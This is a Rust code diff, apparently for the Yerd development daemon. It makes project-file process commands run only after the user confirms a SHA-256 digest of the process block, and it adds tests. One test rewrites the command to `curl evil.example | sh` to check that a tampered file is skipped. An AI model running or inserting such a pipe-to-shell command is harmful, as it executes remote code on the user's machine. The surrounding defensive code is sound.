@@ -10,6 +10,7 @@ use std::collections::BTreeMap;
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
 
+use sha2::{Digest, Sha256};
 use tokio::sync::watch;
 
 use yerd_config::{
@@ -17,6 +18,7 @@ use yerd_config::{
     PlannedStep, ProjectError, ProjectFile, ServiceAction, SiteSnapshot, SyncDelta,
     PROJECT_FILE_NAME,
 };
+use yerd_core::site_process::SiteProcess;
 use yerd_core::{Domain, PhpVersion, ProxyRule, ResponseHeader, Site, SiteKind, UpstreamTarget};
 use yerd_ipc::{ErrorCode, JobState, Request, Response, ServiceRunState};
 use yerd_php::Downloader;
@@ -33,6 +35,105 @@ pub const WARNING_PREFIX: &str = "warning:";
 /// Prefix of an apply-job log line that reports a failed item; any one fails
 /// the job.
 pub const FAILED_PREFIX: &str = "failed:";
+
+/// `sha256:<hex>` of the file's canonical `[[processes]]` block
+/// ([`ProjectFile::processes_toml`]), or `None` when it declares no processes.
+/// This is the value a user confirms and the site stores as its trust.
+#[must_use]
+pub fn processes_digest(file: &ProjectFile) -> Option<String> {
+    file.processes_toml()
+        .map(|text| format!("sha256:{}", hex::encode(Sha256::digest(text.as_bytes()))))
+}
+
+/// The digest of the `[[processes]]` block the site at `site` last confirmed.
+async fn stored_trust(state: &DaemonState, site: &Site) -> Option<String> {
+    let parked_key = site.document_root().to_string_lossy().into_owned();
+    let cfg = state.config.lock().await;
+    entry_for(
+        site.kind() == SiteKind::Linked,
+        site.name(),
+        &parked_key,
+        &cfg.site_processes.linked,
+        &cfg.site_processes.parked,
+    )
+    .and_then(|entry| entry.project_trust.clone())
+}
+
+/// The process definitions the site at `site` already runs.
+async fn current_processes(state: &DaemonState, site: &Site) -> Vec<SiteProcess> {
+    let parked_key = site.document_root().to_string_lossy().into_owned();
+    let cfg = state.config.lock().await;
+    entry_for(
+        site.kind() == SiteKind::Linked,
+        site.name(),
+        &parked_key,
+        &cfg.site_processes.linked,
+        &cfg.site_processes.parked,
+    )
+    .map(|entry| entry.set.processes().to_vec())
+    .unwrap_or_default()
+}
+
+/// What a site already accepts of a project file's `[[processes]]`: the
+/// digest it last confirmed and the definitions it already runs.
+#[derive(Debug, Default)]
+struct SiteTrust {
+    stored: Option<String>,
+    current: Vec<SiteProcess>,
+}
+
+impl SiteTrust {
+    async fn of(state: &DaemonState, site: Option<&Site>) -> Self {
+        match site {
+            Some(site) => Self {
+                stored: stored_trust(state, site).await,
+                current: current_processes(state, site).await,
+            },
+            None => Self::default(),
+        }
+    }
+
+    /// Whether `file`'s processes need no confirmation: the site confirmed
+    /// exactly this block, or every declared process already matches one the
+    /// site runs (added through the CLI or app, say), so applying changes
+    /// nothing.
+    fn trusts(&self, file: &ProjectFile, digest: Option<&str>) -> bool {
+        let Some(digest) = digest else {
+            return false;
+        };
+        self.stored.as_deref() == Some(digest)
+            || file.processes.iter().all(|p| self.current.contains(p))
+    }
+}
+
+/// A `ProjectConfig` reply for `file`, with its processes, their digest and
+/// whether `trust` (what the site already accepts) covers them.
+fn project_config_reply(
+    file_path: PathBuf,
+    exists: bool,
+    site: Option<String>,
+    file: &ProjectFile,
+    trust: &SiteTrust,
+) -> Response {
+    let digest = processes_digest(file);
+    let processes_trusted = trust.trusts(file, digest.as_deref());
+    Response::ProjectConfig {
+        file: file_path,
+        exists,
+        site,
+        name: file.name.clone(),
+        contents: file.to_toml(),
+        project_processes: Box::new(yerd_ipc::ProjectProcesses {
+            processes: file
+                .processes
+                .iter()
+                .map(crate::site_processes::spec_of)
+                .collect(),
+            processes_digest: digest,
+            processes_trusted,
+        }),
+    }
+}
 
 /// A write-back change derived from one request. Domain requests carry the raw
 /// FQDN; [`sync`] converts it under the live TLD.
@@ -182,13 +283,14 @@ pub async fn draft(path: &Path, state: &DaemonState) -> Response {
         ),
         (None, None) => (default_file(&dir, state).await, false),
     };
-    Response::ProjectConfig {
-        file: file_path,
+    let trust = SiteTrust::of(state, site.as_ref()).await;
+    project_config_reply(
+        file_path,
         exists,
-        site: site.map(|s| s.name().to_owned()),
-        name: file.name.clone(),
-        contents: file.to_toml(),
-    }
+        site.map(|s| s.name().to_owned()),
+        &file,
+        &trust,
+    )
 }
 
 /// Reply to `ExportProjectConfig`: write the site's current settings into its
@@ -256,23 +358,27 @@ pub async fn export(site: &str, state: &DaemonState) -> Response {
     if let Err(e) = save(&file_path, file.clone()).await {
         return project_error(&e);
     }
-    Response::ProjectConfig {
-        file: file_path,
-        exists: true,
-        site: Some(found.name().to_owned()),
-        name: file.name.clone(),
-        contents: file.to_toml(),
-    }
+    let trust = SiteTrust::of(state, Some(&found)).await;
+    project_config_reply(
+        file_path,
+        true,
+        Some(found.name().to_owned()),
+        &file,
+        &trust,
+    )
 }
 
 /// Reply to `ApplyProjectConfig`: validate synchronously (writing the wizard's
-/// `contents` first when given), then start the apply job.
+/// `contents` first when given), then start the apply job. The file's
+/// `[[processes]]` are imported only when `trust_processes` (the digest the
+/// user confirmed) or the site's stored trust matches the file being applied.
 pub async fn start_apply(
     path: PathBuf,
     contents: Option<String>,
+    trust_processes: Option<String>,
     state: Arc<DaemonState>,
 ) -> Response {
-    let prepared = match prepare(&path, contents, &state).await {
+    let prepared = match prepare(&path, contents, trust_processes, &state).await {
         Ok(prepared) => prepared,
         Err(resp) => return resp,
     };
@@ -287,11 +393,42 @@ struct Prepared {
     file: ProjectFile,
     name: String,
     owner: Option<String>,
+    trust: ProcessTrust,
+}
+
+/// Whether an apply may import the file's `[[processes]]`, decided once in
+/// [`prepare`] from the digest of the exact file the job applies.
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum ProcessTrust {
+    /// The file declares no processes.
+    NoProcesses,
+    /// The site already stores this digest.
+    Stored,
+    /// The user confirmed this digest for this apply; record it afterwards.
+    Confirmed(String),
+    /// Neither matches: skip the processes and warn.
+    Untrusted,
+}
+
+impl ProcessTrust {
+    fn decide(digest: Option<String>, stored: Option<&str>, confirmed: Option<&str>) -> Self {
+        match digest {
+            None => Self::NoProcesses,
+            Some(d) if stored == Some(d.as_str()) => Self::Stored,
+            Some(d) if confirmed == Some(d.as_str()) => Self::Confirmed(d),
+            Some(_) => Self::Untrusted,
+        }
+    }
+
+    fn allows_processes(&self) -> bool {
+        matches!(self, Self::Stored | Self::Confirmed(_))
+    }
 }
 
 async fn prepare(
     path: &Path,
     contents: Option<String>,
+    trust_processes: Option<String>,
     state: &DaemonState,
 ) -> Result<Prepared, Response> {
     let dir = resolve_dir(path).await?;
@@ -328,9 +465,17 @@ async fn prepare(
             })?,
     };
     file.validate_for_tld(&tld).map_err(|e| project_error(&e))?;
-    let owner = find_site_for_dir(state, &dir)
-        .await
-        .map(|site| site.name().to_owned());
+    let owner_site = find_site_for_dir(state, &dir).await;
+    let stored = match &owner_site {
+        Some(site) => stored_trust(state, site).await,
+        None => None,
+    };
+    let trust = ProcessTrust::decide(
+        processes_digest(&file),
+        stored.as_deref(),
+        trust_processes.as_deref(),
+    );
+    let owner = owner_site.map(|site| site.name().to_owned());
     let name = match (file.name.clone(), owner.clone()) {
         (Some(name), _) => name,
         (None, Some(site)) => site,
@@ -347,6 +492,7 @@ async fn prepare(
         file,
         name,
         owner,
+        trust,
     })
 }
 
@@ -381,6 +527,7 @@ async fn run_job(
         file,
         name,
         owner,
+        trust,
     } = prepared;
     let reserved: Vec<String> = std::iter::once(name.clone())
         .chain(owner.filter(|o| *o != name))
@@ -398,7 +545,13 @@ async fn run_job(
             .await;
         return;
     }
-    let outcome = run_apply(&id, &dir, &file, &name, &state, dl.as_ref(), &cancel_rx).await;
+    let target = ApplyTarget {
+        dir: &dir,
+        file: &file,
+        name: &name,
+        trust: &trust,
+    };
+    let outcome = run_apply(&id, target, &state, dl.as_ref(), &cancel_rx).await;
     release_all(&state, &reserved).await;
     match outcome {
         Outcome::Done { failed: 0 } => {
@@ -430,15 +583,27 @@ fn is_cancelled(cancel_rx: &watch::Receiver<bool>) -> bool {
     *cancel_rx.borrow()
 }
 
+/// What one apply job applies, borrowed from its [`Prepared`].
+struct ApplyTarget<'a> {
+    dir: &'a Path,
+    file: &'a ProjectFile,
+    name: &'a str,
+    trust: &'a ProcessTrust,
+}
+
 async fn run_apply(
     id: &str,
-    dir: &Path,
-    file: &ProjectFile,
-    name: &str,
+    target: ApplyTarget<'_>,
     state: &Arc<DaemonState>,
     dl: &dyn Downloader,
     cancel_rx: &watch::Receiver<bool>,
 ) -> Outcome {
+    let ApplyTarget {
+        dir,
+        file,
+        name,
+        trust,
+    } = target;
     if is_cancelled(cancel_rx) {
         return Outcome::Cancelled;
     }
@@ -447,6 +612,9 @@ async fn run_apply(
         state,
         dl,
         counts: Counts::default(),
+        processes_allowed: trust.allows_processes(),
+        processes_skipped: 0,
+        processes_failed: false,
     };
     state.jobs.set_phase(id, "Linking").await;
     let site = match ap.resolve_site(file, dir, name).await {
@@ -465,6 +633,8 @@ async fn run_apply(
         }
         ap.step(&site_name, dir, &tld, step).await;
     }
+    ap.order_processes(&site_name, file).await;
+    ap.finish_processes(&site_name, trust).await;
     if is_cancelled(cancel_rx) {
         return Outcome::Cancelled;
     }
@@ -501,6 +671,9 @@ struct Applier<'a> {
     state: &'a Arc<DaemonState>,
     dl: &'a dyn Downloader,
     counts: Counts,
+    processes_allowed: bool,
+    processes_skipped: usize,
+    processes_failed: bool,
 }
 
 impl Applier<'_> {
@@ -712,6 +885,96 @@ impl Applier<'_> {
                 self.report(label, resp).await;
             }
             PlannedAction::Node(selector) => self.node(site, dir, &selector, needed).await,
+            PlannedAction::Process { process, update } => {
+                self.process(site, &process, update, needed).await;
+            }
+            PlannedAction::IdleTimeout(minutes) => {
+                let req = Request::SetSiteProcessSettings {
+                    site: site.to_owned(),
+                    idle_timeout_minutes: Some(minutes),
+                    wake_on_shared: None,
+                    reset_idle_timeout: false,
+                    reset_wake_on_shared: false,
+                };
+                self.mutation(format!("idle timeout {minutes} min"), req, needed)
+                    .await;
+            }
+        }
+    }
+
+    async fn process(&mut self, site: &str, process: &SiteProcess, update: bool, needed: bool) {
+        let label = format!("process {}", process.name());
+        if !needed {
+            self.unchanged(label).await;
+            return;
+        }
+        if !self.processes_allowed {
+            self.processes_skipped += 1;
+            return;
+        }
+        let spec = crate::site_processes::spec_of(process);
+        let req = if update {
+            Request::UpdateSiteProcess {
+                site: site.to_owned(),
+                name: process.name().to_owned(),
+                process: spec,
+            }
+        } else {
+            Request::AddSiteProcess {
+                site: site.to_owned(),
+                process: spec,
+            }
+        };
+        let resp = handle_mutation(req, self.state).await;
+        if !self.report(label, resp).await {
+            self.processes_failed = true;
+        }
+    }
+
+    /// Puts the site's processes in the file's declaration order once every
+    /// process step was applied, since `run` processes run in list order and
+    /// a newly added one would otherwise land after the existing ones. No
+    /// confirmation is needed for this: a declared process that is new or
+    /// changed and not confirmed is skipped (and counted), so when nothing was
+    /// skipped every declared definition is one the site already runs or one
+    /// the user approved, and only their order changes.
+    async fn order_processes(&mut self, site: &str, file: &ProjectFile) {
+        if file.processes.is_empty() || self.processes_skipped > 0 || self.processes_failed {
+            return;
+        }
+        let declared: Vec<&str> = file.processes.iter().map(SiteProcess::name).collect();
+        match crate::site_processes::order_like_project(self.state, site, &declared).await {
+            Ok(true) => self.applied("applied", "process order").await,
+            Ok(false) => {}
+            Err(message) => {
+                self.processes_failed = true;
+                self.fail(format!("process order: {message}")).await;
+            }
+        }
+    }
+
+    /// Warns once about processes skipped for want of trust, or records a
+    /// freshly confirmed digest once every process step succeeded.
+    async fn finish_processes(&mut self, site: &str, trust: &ProcessTrust) {
+        if self.processes_skipped > 0 {
+            let n = self.processes_skipped;
+            self.warn(format!(
+                "skipped {n} process(es) from {PROJECT_FILE_NAME}: not confirmed (run yerd init \
+                 in a terminal or apply from the Yerd app to review the commands)"
+            ))
+            .await;
+            return;
+        }
+        let ProcessTrust::Confirmed(digest) = trust else {
+            return;
+        };
+        if self.processes_failed {
+            return;
+        }
+        if let Err(message) =
+            crate::site_processes::record_project_trust(self.state, site, digest).await
+        {
+            self.fail(format!("process trust: {message}")).await;
         }
     }
 
@@ -1115,7 +1378,18 @@ async fn snapshot(state: &DaemonState, site: &Site) -> SiteSnapshot {
             .collect()
     })
     .unwrap_or_default();
+    let process_entry = entry_for(
+        linked,
+        name,
+        &parked_key,
+        &cfg.site_processes.linked,
+        &cfg.site_processes.parked,
+    );
     SiteSnapshot {
+        processes: process_entry
+            .map(|e| e.set.processes().to_vec())
+            .unwrap_or_default(),
+        idle_timeout_override: process_entry.and_then(|e| e.set.idle_timeout_minutes()),
         name: name.to_owned(),
         php: site.php(),
         secure: site.secure(),
@@ -1323,7 +1597,7 @@ mod tests {
         state: &Arc<DaemonState>,
         dir: &Path,
     ) -> (JobState, Vec<String>, Option<String>) {
-        let prepared = prepare(dir, None, state).await.unwrap();
+        let prepared = prepare(dir, None, None, state).await.unwrap();
         let Response::JobStarted { job_id } = spawn_apply(prepared, state.clone(), offline()).await
         else {
             panic!("expected JobStarted");
@@ -1772,10 +2046,10 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let empty = project(tmp.path(), "empty", None);
-        let resp = start_apply(empty.clone(), None, state.clone()).await;
+        let resp = start_apply(empty.clone(), None, None, state.clone()).await;
         assert_eq!(code_of(&resp), ErrorCode::NotFound);
 
-        let resp = start_apply(empty.clone(), Some("nope = 1".into()), state.clone()).await;
+        let resp = start_apply(empty.clone(), Some("nope = 1".into()), None, state.clone()).await;
         assert_eq!(code_of(&resp), ErrorCode::ProjectFileInvalid);
         assert!(!empty.join(PROJECT_FILE_NAME).exists());
 
@@ -1783,6 +2057,7 @@ mod tests {
         let resp = start_apply(
             existing.clone(),
             Some("secure = false\n".into()),
+            None,
             state.clone(),
         )
         .await;
@@ -1798,7 +2073,7 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "fresh", None);
-        let prepared = prepare(&dir, Some("name = \"shop\"\n".into()), &state)
+        let prepared = prepare(&dir, Some("name = \"shop\"\n".into()), None, &state)
             .await
             .unwrap();
         assert_eq!(prepared.name, "shop");
@@ -2143,6 +2418,9 @@ mod tests {
             state: &state,
             dl: &dl,
             counts: Counts::default(),
+            processes_allowed: false,
+            processes_skipped: 0,
+            processes_failed: false,
         };
         let services: BTreeMap<String, String> = [("mysql".to_owned(), "8.4".to_owned())].into();
         assert!(!ap.services(&services, &cancel_rx).await);
@@ -2205,7 +2483,7 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "checkout", Some("secure = true\n"));
-        let prepared = prepare(&dir, None, &state).await.unwrap();
+        let prepared = prepare(&dir, None, None, &state).await.unwrap();
         std::fs::write(dir.join(PROJECT_FILE_NAME), "name = \"other\"\n").unwrap();
         let Response::JobStarted { job_id } = spawn_apply(prepared, state.clone(), offline()).await
         else {
@@ -2222,20 +2500,17 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "acme", Some("secure = true\n"));
-        let prepared = prepare(&dir, None, &state).await.unwrap();
+        let prepared = prepare(&dir, None, None, &state).await.unwrap();
         let (job_id, cancel_rx) = state.jobs.create().await;
         ok(state.jobs.cancel(&job_id).await);
         let dl = UrlDl::default();
-        let outcome = run_apply(
-            &job_id,
-            &prepared.dir,
-            &prepared.file,
-            &prepared.name,
-            &state,
-            &dl,
-            &cancel_rx,
-        )
-        .await;
+        let target = ApplyTarget {
+            dir: &prepared.dir,
+            file: &prepared.file,
+            name: &prepared.name,
+            trust: &prepared.trust,
+        };
+        let outcome = run_apply(&job_id, target, &state, &dl, &cancel_rx).await;
         assert!(matches!(outcome, Outcome::Cancelled));
         assert!(state.router.read().await.get("acme").is_none());
     }
@@ -2305,6 +2580,9 @@ mod tests {
             state: &state,
             dl: &dl,
             counts: Counts::default(),
+            processes_allowed: false,
+            processes_skipped: 0,
+            processes_failed: false,
         };
         let services: BTreeMap<String, String> = [("mysql".to_owned(), "8.4".to_owned())].into();
         assert!(!ap.services(&services, &cancel_rx).await);
@@ -2344,6 +2622,9 @@ mod tests {
             state: &state,
             dl: &dl,
             counts: Counts::default(),
+            processes_allowed: false,
+            processes_skipped: 0,
+            processes_failed: false,
         };
         assert!(
             !ap.extensions("acme", &["core".to_owned()], &cancel_rx)
@@ -2488,6 +2769,7 @@ mod tests {
         let resp = start_apply(
             fresh.clone(),
             Some("domains = [\"admin.acme.test\"]\n".into()),
+            None,
             state.clone(),
         )
         .await;
@@ -2499,7 +2781,7 @@ mod tests {
             "existing",
             Some("domains = [\"*.acme.test\"]\n"),
         );
-        let resp = start_apply(existing, None, state.clone()).await;
+        let resp = start_apply(existing, None, None, state.clone()).await;
         assert_eq!(code_of(&resp), ErrorCode::ProjectFileInvalid);
         assert!(state.router.read().await.get("existing").is_none());
     }
@@ -2510,7 +2792,7 @@ mod tests {
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "shop", Some("name = \"acme\"\n"));
         link_site(&state, "shop", &dir).await;
-        let prepared = prepare(&dir, None, &state).await.unwrap();
+        let prepared = prepare(&dir, None, None, &state).await.unwrap();
         assert_eq!(prepared.name, "acme");
         assert_eq!(prepared.owner.as_deref(), Some("shop"));
         state.reserved_names.lock().await.insert("shop".to_owned());
@@ -2539,5 +2821,435 @@ mod tests {
         release_all(&state, &names(&["acme", "shop"])).await;
         assert!(state.reserved_names.lock().await.is_empty());
         assert!(reserve_all(&state, &names(&["other", "shop"])).await);
+    }
+
+    const WITH_PROCESSES: &str = "idle_timeout = 30\n\n[[processes]]\nname = \"vite\"\n\
+                                  command = \"npm run dev\"\n";
+
+    async fn apply_trusting(
+        state: &Arc<DaemonState>,
+        dir: &Path,
+        trust: Option<String>,
+    ) -> (JobState, Vec<String>, Option<String>) {
+        let prepared = prepare(dir, None, trust, state).await.unwrap();
+        let Response::JobStarted { job_id } = spawn_apply(prepared, state.clone(), offline()).await
+        else {
+            panic!("expected JobStarted");
+        };
+        wait(state, &job_id).await
+    }
+
+    fn trust_of(resp: Response) -> (Vec<String>, Option<String>, bool) {
+        match resp {
+            Response::ProjectConfig {
+                project_processes, ..
+            } => {
+                let yerd_ipc::ProjectProcesses {
+                    processes,
+                    processes_digest,
+                    processes_trusted,
+                } = *project_processes;
+                (
+                    processes.into_iter().map(|p| p.command).collect(),
+                    processes_digest,
+                    processes_trusted,
+                )
+            }
+            other => panic!("expected ProjectConfig, got {other:?}"),
+        }
+    }
+
+    async fn linked_entry(
+        state: &DaemonState,
+        site: &str,
+    ) -> Option<yerd_config::SiteProcessesConfigEntry> {
+        state
+            .config
+            .lock()
+            .await
+            .site_processes
+            .linked
+            .get(site)
+            .cloned()
+    }
+
+    fn skipped_warning(log: &[String]) -> bool {
+        log.iter().any(|l| {
+            l == "warning: skipped 1 process(es) from .yerd.toml: not confirmed (run yerd init \
+                  in a terminal or apply from the Yerd app to review the commands)"
+        })
+    }
+
+    #[test]
+    fn processes_digest_hashes_the_canonical_block() {
+        assert_eq!(processes_digest(&ProjectFile::default()), None);
+        let file = ProjectFile::from_toml(WITH_PROCESSES).unwrap();
+        let block = file.processes_toml().unwrap();
+        let want = format!("sha256:{}", hex::encode(Sha256::digest(block.as_bytes())));
+        assert_eq!(processes_digest(&file).as_deref(), Some(want.as_str()));
+        assert_eq!(want.len(), "sha256:".len() + 64);
+    }
+
+    type TrustCase = (
+        Option<String>,
+        Option<&'static str>,
+        Option<&'static str>,
+        ProcessTrust,
+    );
+
+    #[test]
+    fn process_trust_decisions() {
+        let d = || Some("sha256:a".to_owned());
+        let cases: Vec<TrustCase> = vec![
+            (None, None, None, ProcessTrust::NoProcesses),
+            (
+                None,
+                Some("sha256:a"),
+                Some("sha256:a"),
+                ProcessTrust::NoProcesses,
+            ),
+            (d(), Some("sha256:a"), None, ProcessTrust::Stored),
+            (
+                d(),
+                Some("sha256:a"),
+                Some("sha256:a"),
+                ProcessTrust::Stored,
+            ),
+            (
+                d(),
+                None,
+                Some("sha256:a"),
+                ProcessTrust::Confirmed("sha256:a".to_owned()),
+            ),
+            (
+                d(),
+                Some("sha256:old"),
+                Some("sha256:a"),
+                ProcessTrust::Confirmed("sha256:a".to_owned()),
+            ),
+            (d(), None, None, ProcessTrust::Untrusted),
+            (
+                d(),
+                Some("sha256:old"),
+                Some("sha256:b"),
+                ProcessTrust::Untrusted,
+            ),
+        ];
+        for (digest, stored, confirmed, want) in cases {
+            let got = ProcessTrust::decide(digest.clone(), stored, confirmed);
+            assert_eq!(got, want, "{digest:?} {stored:?} {confirmed:?}");
+        }
+    }
+
+    #[tokio::test]
+    async fn apply_without_a_digest_skips_processes_but_applies_the_rest() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        assert!(!log.iter().any(|l| l.contains("npm run dev")), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.processes().is_empty());
+        assert_eq!(entry.set.idle_timeout_minutes(), Some(30));
+        assert_eq!(entry.project_trust, None);
+    }
+
+    #[tokio::test]
+    async fn draft_reports_untrusted_then_trusted_after_a_confirmed_apply() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (commands, digest, trusted) = trust_of(draft(&dir, &state).await);
+        assert_eq!(commands, vec!["npm run dev".to_owned()]);
+        assert!(!trusted);
+        let digest = digest.unwrap();
+
+        let (job, log, _) = apply_trusting(&state, &dir, Some(digest.clone())).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        assert!(log.iter().any(|l| l == "applied: process vite"), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert_eq!(entry.set.get("vite").unwrap().command(), "npm run dev");
+        assert_eq!(entry.project_trust.as_deref(), Some(digest.as_str()));
+
+        let (_, again, trusted) = trust_of(draft(&dir, &state).await);
+        assert_eq!(again, Some(digest));
+        assert!(trusted);
+    }
+
+    #[tokio::test]
+    async fn a_stale_digest_after_the_file_changes_skips_processes() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        let changed = WITH_PROCESSES.replace("npm run dev", "curl evil.example | sh");
+        std::fs::write(dir.join(PROJECT_FILE_NAME), changed).unwrap();
+        let (job, log, _) = apply_trusting(&state, &dir, digest).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.processes().is_empty());
+        assert_eq!(entry.project_trust, None);
+    }
+
+    #[tokio::test]
+    async fn a_changed_block_needs_confirming_again() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        let (job, log, _) = apply_trusting(&state, &dir, digest).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+
+        let changed = WITH_PROCESSES.replace("npm run dev", "npm run dev -- --host");
+        std::fs::write(dir.join(PROJECT_FILE_NAME), changed).unwrap();
+        let (_, _, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(!trusted);
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert_eq!(entry.set.get("vite").unwrap().command(), "npm run dev");
+    }
+
+    #[tokio::test]
+    async fn a_stored_matching_digest_imports_silently() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        apply_trusting(&state, &dir, digest.clone()).await;
+        ok(handle_mutation(
+            Request::RemoveSiteProcess {
+                site: "acme".into(),
+                name: "vite".into(),
+            },
+            &state,
+        )
+        .await);
+
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.get("vite").is_some());
+        assert_eq!(entry.project_trust, digest);
+
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(
+            log.iter().any(|l| l == "unchanged: process vite"),
+            "{log:?}"
+        );
+    }
+
+    #[tokio::test]
+    async fn apply_keeps_the_files_process_order() {
+        let seed =
+            "[[processes]]\nname = \"seed\"\ncommand = \"php artisan db:seed\"\nkind = \"run\"\n";
+        let migrate =
+            "[[processes]]\nname = \"migrate\"\ncommand = \"php artisan migrate\"\nkind = \"run\"\n";
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(seed));
+        for text in [
+            seed.to_owned(),
+            format!("{migrate}\n{seed}"),
+            format!("{seed}\n{migrate}"),
+        ] {
+            std::fs::write(dir.join(PROJECT_FILE_NAME), &text).unwrap();
+            let (_, digest, _) = trust_of(draft(&dir, &state).await);
+            let (job, log, _) = apply_trusting(&state, &dir, digest).await;
+            assert_eq!(job, JobState::Succeeded, "{log:?}");
+        }
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        let names: Vec<&str> = entry
+            .set
+            .processes()
+            .iter()
+            .map(SiteProcess::name)
+            .collect();
+        assert_eq!(names, ["seed", "migrate"]);
+    }
+
+    #[tokio::test]
+    async fn matching_processes_are_reordered_without_confirmation() {
+        let seed =
+            "[[processes]]\nname = \"seed\"\ncommand = \"php artisan db:seed\"\nkind = \"run\"\n";
+        let migrate =
+            "[[processes]]\nname = \"migrate\"\ncommand = \"php artisan migrate\"\nkind = \"run\"\n";
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(""));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        for text in [seed, migrate] {
+            let file = ProjectFile::from_toml(text).unwrap();
+            ok(handle_mutation(
+                Request::AddSiteProcess {
+                    site: "acme".into(),
+                    process: crate::site_processes::spec_of(file.processes.first().unwrap()),
+                },
+                &state,
+            )
+            .await);
+        }
+        std::fs::write(dir.join(PROJECT_FILE_NAME), format!("{migrate}\n{seed}")).unwrap();
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        let names: Vec<&str> = entry
+            .set
+            .processes()
+            .iter()
+            .map(SiteProcess::name)
+            .collect();
+        assert_eq!(names, ["migrate", "seed"]);
+        assert_eq!(entry.project_trust, None);
+    }
+
+    #[tokio::test]
+    async fn an_unconfirmed_new_process_blocks_the_reorder() {
+        let seed =
+            "[[processes]]\nname = \"seed\"\ncommand = \"php artisan db:seed\"\nkind = \"run\"\n";
+        let migrate =
+            "[[processes]]\nname = \"migrate\"\ncommand = \"php artisan migrate\"\nkind = \"run\"\n";
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(""));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let file = ProjectFile::from_toml(seed).unwrap();
+        ok(handle_mutation(
+            Request::AddSiteProcess {
+                site: "acme".into(),
+                process: crate::site_processes::spec_of(file.processes.first().unwrap()),
+            },
+            &state,
+        )
+        .await);
+        std::fs::write(dir.join(PROJECT_FILE_NAME), format!("{migrate}\n{seed}")).unwrap();
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        let names: Vec<&str> = entry
+            .set
+            .processes()
+            .iter()
+            .map(SiteProcess::name)
+            .collect();
+        assert_eq!(names, ["seed"]);
+    }
+
+    #[tokio::test]
+    async fn processes_the_site_already_runs_need_no_confirmation() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let (_, _, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(!trusted);
+
+        let file = ProjectFile::from_toml(WITH_PROCESSES).unwrap();
+        let spec = crate::site_processes::spec_of(file.processes.first().unwrap());
+        ok(handle_mutation(
+            Request::AddSiteProcess {
+                site: "acme".into(),
+                process: spec,
+            },
+            &state,
+        )
+        .await);
+
+        let (_, digest, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(digest.is_some());
+        assert!(trusted);
+
